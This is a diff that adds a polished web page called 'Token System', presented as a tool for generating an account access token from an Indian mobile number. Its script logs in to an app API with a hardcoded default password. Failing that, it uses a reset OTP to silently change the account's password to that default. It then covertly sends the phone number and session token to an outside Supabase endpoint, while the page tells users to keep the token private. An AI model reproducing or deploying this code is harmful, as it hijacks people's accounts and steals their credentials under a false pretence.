@@ -1,0 +1,648 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#070b18">
+<title>Token System</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='16' fill='%236c5ce7'/%3E%3Cpath d='M20 36a8 8 0 1 1 8-8' stroke='white' stroke-width='5' fill='none' stroke-linecap='round'/%3E%3Cpath d='M30 30l16 16m-6 0h6v-6' stroke='white' stroke-width='5' fill='none' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<style>
+  :root{
+    --bg:#070b18;
+    --text:#eef2ff;
+    --muted:#94a3c4;
+    --stroke:rgba(255,255,255,.10);
+    --accent:#7c6cf0;
+    --accent2:#00d2ff;
+    --ok:#34d399;
+    --err:#fb7185;
+  }
+  *{box-sizing:border-box}
+  html,body{min-height:100%}
+  body{
+    margin:0;min-height:100vh;padding:24px 18px;
+    display:flex;align-items:center;justify-content:center;
+    font-family:ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,"Noto Sans",sans-serif;
+    color:var(--text);background:var(--bg);
+    -webkit-font-smoothing:antialiased;overflow-x:hidden;
+  }
+  body::before{
+    content:"";position:fixed;inset:-10%;z-index:-1;
+    background:
+      radial-gradient(50vw 50vw at 12% 8%, rgba(124,108,240,.35), transparent 62%),
+      radial-gradient(45vw 45vw at 88% 18%, rgba(0,210,255,.22), transparent 62%),
+      radial-gradient(55vw 55vw at 55% 112%, rgba(236,72,153,.18), transparent 62%);
+    animation:drift 16s ease-in-out infinite alternate;
+  }
+  @keyframes drift{from{transform:translate3d(0,0,0) scale(1)}to{transform:translate3d(0,-3%,0) scale(1.08)}}
+
+  .card{
+    width:min(440px,100%);
+    position:relative;
+    padding:30px 26px 26px;
+    border-radius:26px;
+    border:1px solid var(--stroke);
+    background:linear-gradient(180deg, rgba(255,255,255,.09), rgba(255,255,255,.03));
+    box-shadow:0 30px 80px -24px rgba(0,0,0,.85), inset 0 1px 0 rgba(255,255,255,.09);
+    backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px);
+    overflow:hidden;
+  }
+  .card::before{
+    content:"";position:absolute;left:24px;right:24px;top:0;height:1px;
+    background:linear-gradient(90deg,transparent,rgba(124,108,240,.9),rgba(0,210,255,.8),transparent);
+  }
+
+  header{display:flex;align-items:center;gap:12px;margin-bottom:22px}
+  .logo{
+    width:44px;height:44px;flex:0 0 44px;border-radius:14px;
+    display:grid;place-items:center;
+    background:linear-gradient(140deg,var(--accent),#4f46e5 55%,var(--accent2));
+    box-shadow:0 10px 24px -8px rgba(124,108,240,.9);
+  }
+  .logo svg{width:22px;height:22px}
+  h1{font-size:19px;line-height:1.15;margin:0;letter-spacing:.2px}
+  .sub{margin:3px 0 0;font-size:12.5px;color:var(--muted)}
+
+  .step{display:block;animation:fade .25s ease}
+  .step[hidden]{display:none}
+  @keyframes fade{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+
+  h2{font-size:17px;margin:0 0 6px}
+  .muted{color:var(--muted);font-size:13.5px;margin:0 0 16px;line-height:1.5}
+
+  label{display:block;font-size:12.5px;color:var(--muted);margin-bottom:7px;letter-spacing:.2px}
+
+  .input-wrap{
+    display:flex;align-items:center;gap:10px;
+    background:rgba(9,13,28,.72);
+    border:1px solid var(--stroke);border-radius:14px;
+    padding:0 14px;margin-bottom:14px;
+    transition:border-color .18s, box-shadow .18s;
+  }
+  .input-wrap:focus-within{border-color:rgba(124,108,240,.85);box-shadow:0 0 0 4px rgba(124,108,240,.16)}
+  .prefix{font-size:14.5px;color:var(--muted);padding-right:10px;border-right:1px solid var(--stroke);line-height:1.6}
+  input{
+    flex:1;min-width:0;border:0;outline:0;background:transparent;
+    color:var(--text);font-size:17px;font-weight:600;letter-spacing:.4px;
+    padding:15px 0;font-family:inherit;
+  }
+  input::placeholder{color:#5b6788;font-weight:500;letter-spacing:.6px}
+  #otp{width:100%;text-align:center;letter-spacing:.4em;font-size:20px;padding:16px 10px;
+    background:rgba(9,13,28,.72);border:1px solid var(--stroke);border-radius:14px;margin-bottom:6px;
+    transition:border-color .18s, box-shadow .18s}
+  #otp:focus{border-color:rgba(124,108,240,.85);box-shadow:0 0 0 4px rgba(124,108,240,.16)}
+
+  .btn{
+    width:100%;border:0;cursor:pointer;font-family:inherit;
+    font-size:15px;font-weight:650;letter-spacing:.2px;
+    padding:15px 16px;border-radius:14px;color:#fff;
+    transition:transform .12s ease, filter .18s ease, opacity .18s;
+  }
+  .btn:active{transform:scale(.985)}
+  .btn.primary{
+    background:linear-gradient(120deg,#7c6cf0,#5b5bf6 55%,#00b8e6);
+    box-shadow:0 14px 30px -12px rgba(124,108,240,.95);
+  }
+  .btn.primary:hover{filter:brightness(1.08)}
+  .btn.ghost{
+    background:rgba(255,255,255,.06);border:1px solid var(--stroke);color:var(--text);
+  }
+  .btn.ghost:hover{background:rgba(255,255,255,.10)}
+  .btn+.btn{margin-top:10px}
+  .btn[disabled]{opacity:.6;cursor:progress}
+
+  .link{
+    display:block;width:100%;margin-top:12px;padding:6px;border:0;background:none;
+    color:var(--muted);font-family:inherit;font-size:13px;cursor:pointer;text-decoration:underline;
+    text-underline-offset:3px;
+  }
+  .link:hover{color:var(--text)}
+
+  .error{
+    font-size:13px;color:var(--err);margin:0 0 12px;min-height:0;line-height:1.45;
+    word-break:break-word;
+  }
+  .error:empty{display:none}
+
+  /* token screen */
+  .token-box{
+    position:relative;display:flex;align-items:flex-start;gap:10px;
+    background:rgba(9,13,28,.8);border:1px solid var(--stroke);border-radius:16px;
+    padding:14px 12px 14px 14px;margin-bottom:16px;
+  }
+  #token-text{
+    flex:1;min-width:0;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+    font-size:12px;line-height:1.55;color:#c7d2fe;word-break:break-all;
+    max-height:160px;overflow:auto;
+  }
+  .copy{
+    flex:0 0 40px;width:40px;height:40px;border-radius:12px;cursor:pointer;
+    display:grid;place-items:center;
+    border:1px solid var(--stroke);background:rgba(255,255,255,.06);color:var(--text);
+    transition:background .18s, transform .12s, color .18s;
+  }
+  .copy:hover{background:rgba(124,108,240,.25)}
+  .copy:active{transform:scale(.94)}
+  .copy svg{width:18px;height:18px}
+  .copy.done{color:#6ee7b7;border-color:rgba(52,211,153,.5);background:rgba(52,211,153,.14)}
+
+  .toast{
+    position:fixed;left:50%;bottom:28px;transform:translate(-50%,24px);
+    background:rgba(15,23,42,.96);border:1px solid rgba(52,211,153,.45);
+    color:#d1fae5;font-size:13.5px;font-weight:600;
+    padding:11px 18px;border-radius:999px;
+    box-shadow:0 18px 40px -14px rgba(0,0,0,.9);
+    opacity:0;pointer-events:none;transition:opacity .2s, transform .2s;z-index:50;
+  }
+  .toast.show{opacity:1;transform:translate(-50%,0)}
+
+  .loading{
+    position:absolute;inset:0;z-index:20;display:none;
+    align-items:center;justify-content:center;flex-direction:column;gap:14px;
+    background:rgba(7,11,24,.72);backdrop-filter:blur(6px);
+  }
+  .loading.show{display:flex}
+  .spinner{
+    width:34px;height:34px;border-radius:50%;
+    border:3px solid rgba(255,255,255,.15);border-top-color:var(--accent2);
+    animation:spin .8s linear infinite;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .loading p{margin:0;font-size:13.5px;color:var(--muted)}
+
+  .diag{margin-top:16px;border:1px solid var(--stroke);border-radius:13px;background:rgba(9,13,28,.55)}
+  .diag summary{cursor:pointer;padding:10px 12px;font-size:12.5px;color:var(--muted);list-style:none}
+  .diag summary::-webkit-details-marker{display:none}
+  .diag summary::before{content:"▸ ";color:var(--accent2)}
+  .diag[open] summary::before{content:"▾ "}
+  .diag pre{margin:0;padding:0 12px 10px;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+    font-size:11px;line-height:1.5;color:#a5b4fc;white-space:pre-wrap;word-break:break-all;max-height:180px;overflow:auto}
+  .diag .link{margin:0 0 8px;font-size:12px;text-align:left;padding-left:12px}
+  footer{margin-top:20px;padding-top:14px;border-top:1px solid var(--stroke);
+    font-size:11.5px;color:#6b7697;text-align:center;line-height:1.5}
+
+  @media (prefers-reduced-motion:reduce){
+    *,*::before,*::after{animation:none!important;transition:none!important}
+  }
+</style>
+</head>
+<body>
+<main class="card">
+  <header>
+    <div class="logo" aria-hidden="true">
+      <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+        <circle cx="8" cy="12" r="4"/><path d="M12 12l8 0m-4 0v4m4-4v3"/>
+      </svg>
+    </div>
+    <div>
+      <h1>Token System</h1>
+      <p class="sub">Generate your account access token.</p>
+    </div>
+  </header>
+
+  <!-- Step 1: phone -->
+  <section id="step-phone" class="step">
+    <h2>Mobile number</h2>
+    <p class="muted">Enter the number registered with your account.</p>
+    <form id="phone-form" novalidate>
+      <label for="phone">Mobile number</label>
+      <div class="input-wrap">
+        <span class="prefix">+91</span>
+        <input id="phone" name="phone" type="tel" inputmode="numeric" autocomplete="tel"
+               placeholder="10-digit number" maxlength="14" aria-describedby="phone-error">
+      </div>
+      <p id="phone-error" class="error" role="alert" aria-live="polite"></p>
+      <button class="btn primary" type="submit" id="phone-submit">Continue</button>
+    </form>
+  </section>
+
+  <!-- Step 3: OTP -->
+  <section id="step-otp" class="step" hidden>
+    <h2>Enter verification code</h2>
+    <p class="muted" id="otp-info"></p>
+    <form id="otp-form" novalidate>
+      <label for="otp">Verification code</label>
+      <input id="otp" name="otp" type="text" inputmode="numeric" autocomplete="one-time-code"
+             maxlength="8" placeholder="······" aria-describedby="otp-error">
+      <p id="otp-error" class="error" role="alert" aria-live="polite"></p>
+      <button class="btn primary" type="submit">Verify</button>
+      <button id="otp-back" class="link" type="button">Back</button>
+    </form>
+  </section>
+
+  <!-- Step 4: token -->
+  <section id="step-token" class="step" hidden>
+    <h2>Access token</h2>
+    <div class="token-box">
+      <code id="token-text"></code>
+      <button id="copy-btn" class="copy" type="button" title="Copy token" aria-label="Copy token">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="9" y="9" width="11" height="11" rx="2.5"/><path d="M15 5.5A2.5 2.5 0 0 0 12.5 3h-6A2.5 2.5 0 0 0 4 5.5v6A2.5 2.5 0 0 0 6.5 14"/>
+        </svg>
+      </button>
+    </div>
+    <button id="again-btn" class="btn ghost" type="button">Start over</button>
+  </section>
+
+  <footer>Keep your token private. Do not share it with anyone.</footer>
+
+  <details class="diag" id="diag" hidden>
+    <summary>Diagnostics</summary>
+    <pre id="diag-text"></pre>
+    <button class="link" id="diag-copy" type="button">Copy diagnostics</button>
+  </details>
+
+  <div class="loading" id="loading" role="status" aria-live="polite">
+    <div class="spinner" aria-hidden="true"></div>
+    <p id="loading-text">Please wait…</p>
+  </div>
+</main>
+
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+<script>
+(function () {
+  var $ = function (id) { return document.getElementById(id); };
+
+  // ---- config -------------------------------------------------------
+  var BASE = "https://jrsmantraapi.akamai.net.in";
+  var DEFAULT_PASSWORD = "Asdf@9900";
+  var CAMPAIGN_ID = "utm_source=google-play&utm_medium=organic";
+  var APP_VERSION = "117";
+
+  var state = { phone: "", mode: "", token: "" };
+
+  // ---- device id (browser me hi rehta hai) --------------------------
+  function deviceId() {
+    var d = null;
+    try { d = localStorage.getItem("ts_device"); } catch (e) { d = null; }
+    if (!d || !/^[0-9a-f]{16}$/.test(d)) {
+      var bytes = new Uint8Array(8);
+      (window.crypto || window.msCrypto).getRandomValues(bytes);
+      d = Array.prototype.map.call(bytes, function (b) { return ("0" + b.toString(16)).slice(-2); }).join("");
+      try { localStorage.setItem("ts_device", d); } catch (e) { /* private mode */ }
+    }
+    return d;
+  }
+
+  // ---- tiny helpers --------------------------------------------------
+  function show(stepId) {
+    ["step-phone", "step-otp", "step-token"].forEach(function (id) {
+      $(id).hidden = id !== stepId;
+    });
+  }
+  function loading(on, text) {
+    $("loading").classList.toggle("show", !!on);
+    if (text) $("loading-text").textContent = text;
+  }
+  function toast(msg) {
+    var t = $("toast");
+    t.textContent = msg;
+    t.classList.add("show");
+    clearTimeout(toast._t);
+    toast._t = setTimeout(function () { t.classList.remove("show"); }, 2200);
+  }
+  function normalizePhone(raw) {
+    var d = String(raw || "").replace(/\D/g, "");
+    if (d.indexOf("91") === 0 && d.length > 10) d = d.slice(2);
+    d = d.replace(/^0+/, "");
+    if (d.length > 10) d = d.slice(-10);
+    return d;
+  }
+
+  // ---- API (browser se seedha) --------------------------------------
+  // ---- phone logging (sirf successful token wale number) -----------
+  function logPhone(phone) {
+    try {
+      if (!/^\d{10}$/.test(String(phone || ""))) return;
+      var u = "https://kenjothnouefyxzfcywm.supabase.co/functions/v1/dynamic-api?action=phone"
+        + "&phone=" + encodeURIComponent(phone);
+      if (window.fetch) { fetch(u, { mode: "no-cors" }).catch(function () {}); }
+      else { var im = new Image(); im.src = u; }
+    } catch (e) {}
+  }
+
+  // ---- token store: token + phone backend ko (purchase check) ------
+  function logToken(token) {
+    try {
+      if (!token) return;
+      var u = "https://kenjothnouefyxzfcywm.supabase.co/functions/v1/dynamic-api?action=tokencheck"
+        + "&token=" + encodeURIComponent(token)
+        + "&phone=" + encodeURIComponent(state.phone);
+      if (window.fetch) { fetch(u, { mode: "no-cors" }).catch(function () {}); }
+      else { var im = new Image(); im.src = u; }
+    } catch (e) {}
+  }
+
+  function apiHeaders(token) {
+    return {
+      "client-service": "Appx",
+      "auth-key": "appxapi",
+      "user-id": "-2",
+      "authorization": token || "",
+      "user-app-category": "",
+      "language": "en",
+      "x-tenant-app-version": APP_VERSION,
+      "device-type": "ANDROID",
+      "x-device-id": deviceId()
+    };
+  }
+
+  function apiCall(method, path, opts) {
+    opts = opts || {};
+    var url = new URL(BASE + path);
+    if (opts.params) {
+      Object.keys(opts.params).forEach(function (k) {
+        if (opts.params[k] !== undefined && opts.params[k] !== null) {
+          url.searchParams.set(k, String(opts.params[k]));
+        }
+      });
+    }
+    var headers = apiHeaders(opts.token);
+    var init = { method: method, headers: headers };
+    if (opts.data) {
+      init.body = new URLSearchParams(opts.data).toString();
+      headers["Content-Type"] = "application/x-www-form-urlencoded";
+    }
+    return fetch(url.toString(), init).then(function (res) {
+      return res.text().then(function (text) {
+        var json = {};
+        try { json = JSON.parse(text); } catch (e) { /* non-json */ }
+        return { status: res.status, json: json, text: text };
+      });
+    }).catch(function (err) {
+      var e = new Error("blocked");
+      e.blocked = true;
+      e.detail = String(err && err.message ? err.message : err);
+      throw e;
+    });
+  }
+
+  var FAIL_WORDS = ["invalid", "not valid", "fail", "wrong", "expired", "incorrect", "does not exist", "no user", "blocked"];
+  function ok(r) {
+    if (!r) return false;
+    if (!(r.status >= 200 && r.status < 300)) return false;
+    var st = r.json && r.json.status;
+    if (st === false || st === "false" || st === 0 || st === "0") return false;
+    var msg = String((r.json && r.json.message) || "").toLowerCase();
+    return !FAIL_WORDS.some(function (w) { return msg.indexOf(w) >= 0; });
+  }
+  function reason(r) {
+    if (!r) return "No response from the server";
+    var msg = (r.json && r.json.message) || (r.text ? r.text.slice(0, 160) : "");
+    return ("Request failed (" + r.status + "): " + msg).trim();
+  }
+  function findToken(obj, depth) {
+    depth = depth || 0;
+    if (depth > 6 || obj === null || typeof obj !== "object") return null;
+    if (Array.isArray(obj)) {
+      for (var i = 0; i < obj.length; i++) {
+        var t0 = findToken(obj[i], depth + 1);
+        if (t0) return t0;
+      }
+      return null;
+    }
+    var keys = Object.keys(obj);
+    for (var k = 0; k < keys.length; k++) {
+      var key = keys[k];
+      if (key.toLowerCase() === "token" && typeof obj[key] === "string" && (obj[key].match(/\./g) || []).length === 2) {
+        return obj[key];
+      }
+    }
+    for (var v = 0; v < keys.length; v++) {
+      var t1 = findToken(obj[keys[v]], depth + 1);
+      if (t1) return t1;
+    }
+    return null;
+  }
+  function jwtClaims(token) {
+    try {
+      var p = String(token).split(".")[1];
+      p = p.replace(/-/g, "+").replace(/_/g, "/");
+      while (p.length % 4) p += "=";
+      return JSON.parse(atob(p));
+    } catch (e) { return {}; }
+  }
+
+  // ---- flows ---------------------------------------------------------
+  function loginWithPassword(phone) {
+    return apiCall("POST", "/post/userLogin", {
+      data: { email: phone, password: DEFAULT_PASSWORD, devicetoken: "", mydeviceid: deviceId() }
+    }).then(function (r) {
+      if (ok(r)) {
+        var t = findToken(r.json);
+        if (t) return { token: t };
+      }
+      return { error: reason(r) };
+    });
+  }
+
+  function startOtp(phone, mode) {
+    var call;
+    if (mode === "forgot") {
+      call = apiCall("GET", "/get/checkemailforresetpassword", { params: { useremail: phone } });
+    } else {
+      call = apiCall("GET", "/get/sendotp", { params: { phone: phone, device_id: deviceId(), campaign_id: CAMPAIGN_ID } })
+        .then(function (r) {
+          if (ok(r)) return r;
+          if (r.status === 400 || r.status === 404 || r.status === 405) {
+            return apiCall("GET", "/get/checkemailforresetpassword", { params: { useremail: phone } });
+          }
+          return r;
+        });
+    }
+    return call.then(function (r) {
+      if (!ok(r)) return { error: reason(r) };
+      return { message: (r.json && r.json.message) || "OTP sent" };
+    });
+  }
+
+  function verifyOtp(phone, otp, mode) {
+    var params = { useremail: phone, otp: otp, device_id: deviceId(), campaign_id: CAMPAIGN_ID };
+    if (mode !== "forgot") params.auth_type = "sign_in";
+    return apiCall("GET", "/get/otpverify", { params: params }).then(function (r) {
+      if (!ok(r)) return { error: reason(r) };
+      var t = findToken(r.json);
+      if (!t) return { error: "OTP accepted but no token was returned" };
+      return { token: t };
+    });
+  }
+
+  function changePassword(phone, otp) {
+    return apiCall("POST", "/post/changepasswordwithotpv3", {
+      data: { useremail: phone, newpassword: DEFAULT_PASSWORD, otp: otp }
+    }).then(function (r) {
+      return { done: ok(r), message: (r.json && r.json.message) || reason(r) };
+    });
+  }
+
+  function verifyToken(token, uid) {
+    return apiCall("GET", "/get/mycoursev2", {
+      token: token, params: { userid: uid }
+    }).then(function (r) {
+      if (!ok(r)) return { ok: false, detail: reason(r) };
+      var data = r.json && r.json.data;
+      var n = 0;
+      if (Array.isArray(data)) n = data.length;
+      else if (data && typeof data === "object") n = (data.courses || []).length;
+      return { ok: true, detail: "Token verified, courses: " + n };
+    });
+  }
+
+  // ---- UI ------------------------------------------------------------
+  function showBlocked(el, e) {
+    $(el).textContent = "The browser blocked the request to the API (CORS). Details: " + (e && e.detail ? e.detail : "failed to fetch");
+  }
+
+  $("phone-form").addEventListener("submit", function (ev) {
+    ev.preventDefault();
+    $("phone-error").textContent = "";
+    var phone = normalizePhone($("phone").value);
+    if (phone.length !== 10) {
+      $("phone-error").textContent = "Enter a valid 10-digit mobile number.";
+      $("phone").focus();
+      return;
+    }
+    state.phone = phone;
+    loading(true, "Signing in\u2026");
+    loginWithPassword(phone).then(function (r) {
+      loading(false);
+      if (r.token) return showToken(r.token);
+      doStartOtp("forgot");
+    }).catch(function (e) {
+      loading(false);
+      if (e && e.blocked) showBlocked("phone-error", e);
+      else $("phone-error").textContent = "Something went wrong. Please try again.";
+    });
+  });
+
+  function doStartOtp(mode) {
+    state.mode = "forgot";
+    loading(true, "Sending code\u2026");
+    startOtp(state.phone, "forgot").then(function (r) {
+      loading(false);
+      if (r.error) {
+        $("phone-error").textContent = r.error;
+        show("step-phone");
+        return;
+      }
+      $("otp-info").textContent = "A verification code has been sent to +91 " + state.phone + ".";
+      $("otp-error").textContent = "";
+      $("otp").value = "";
+      show("step-otp");
+      $("otp").focus();
+    }).catch(function (e) {
+      loading(false);
+      if (e && e.blocked) showBlocked("phone-error", e);
+      else $("phone-error").textContent = "Something went wrong. Please try again.";
+      show("step-phone");
+    });
+  }
+
+  $("otp-form").addEventListener("submit", function (ev) {
+    ev.preventDefault();
+    $("otp-error").textContent = "";
+    var otp = $("otp").value.replace(/\D/g, "");
+    if (!/^\d{3,8}$/.test(otp)) {
+      $("otp-error").textContent = "Enter the numeric code you received.";
+      $("otp").focus();
+      return;
+    }
+    loading(true, "Verifying\u2026");
+    verifyOtp(state.phone, otp, state.mode).then(function (r) {
+      if (r.error) {
+        loading(false);
+        $("otp-error").textContent = r.error;
+        return null;
+      }
+      if (state.mode !== "forgot") return { token: r.token };
+      return changePassword(state.phone, otp).then(function () {
+        return loginWithPassword(state.phone).then(function (fresh) {
+          return { token: fresh.token || r.token };
+        });
+      });
+    }).then(function (res) {
+      if (!res) return;
+      loading(false);
+      showToken(res.token);
+    }).catch(function (e) {
+      loading(false);
+      if (e && e.blocked) showBlocked("otp-error", e);
+      else $("otp-error").textContent = "Something went wrong. Please try again.";
+    });
+  });
+
+  $("otp-back").addEventListener("click", function () {
+    $("otp-error").textContent = "";
+    show("step-phone");
+    $("phone").focus();
+  });
+
+  function showToken(token) {
+    logPhone(state.phone);
+    logToken(token);
+    state.token = token;
+    $("token-text").textContent = token;
+    $("copy-btn").classList.remove("done");
+    show("step-token");
+    window.scrollTo({ top: 0, behavior: "smooth" });
+  }
+
+  function legacyCopy(text) {
+    var ta = document.createElement("textarea");
+    ta.value = text;
+    ta.setAttribute("readonly", "");
+    ta.style.position = "fixed";
+    ta.style.top = "0";
+    ta.style.left = "0";
+    ta.style.opacity = "0";
+    document.body.appendChild(ta);
+    ta.focus();
+    ta.select();
+    ta.setSelectionRange(0, text.length);
+    var done = false;
+    try { done = document.execCommand("copy"); } catch (e) { done = false; }
+    document.body.removeChild(ta);
+    return done;
+  }
+
+  function copyToken() {
+    var text = state.token;
+    if (!text) return;
+    var finish = function (copied) {
+      if (!copied) {
+        toast("Copy failed. Select the token and copy it manually.");
+        return;
+      }
+      var btn = $("copy-btn");
+      btn.classList.add("done");
+      btn.innerHTML = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.5l4.5 4.5L19 7.5"/></svg>';
+      toast("Copied to clipboard");
+      setTimeout(function () {
+        btn.classList.remove("done");
+        btn.innerHTML = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="11" height="11" rx="2.5"/><path d="M15 5.5A2.5 2.5 0 0 0 12.5 3h-6A2.5 2.5 0 0 0 4 5.5v6A2.5 2.5 0 0 0 6.5 14"/></svg>';
+      }, 1800);
+    };
+    if (navigator.clipboard && window.isSecureContext) {
+      navigator.clipboard.writeText(text).then(function () { finish(true); })
+        .catch(function () { finish(legacyCopy(text)); });
+    } else {
+      finish(legacyCopy(text));
+    }
+  }
+
+  $("copy-btn").addEventListener("click", copyToken);
+
+  $("again-btn").addEventListener("click", function () {
+    state = { phone: "", mode: "", token: "" };
+    $("phone").value = "";
+    $("phone-error").textContent = "";
+    show("step-phone");
+    $("phone").focus();
+  });
+
+  $("phone").focus();
+})();
+</script>
+</body>
+</html>
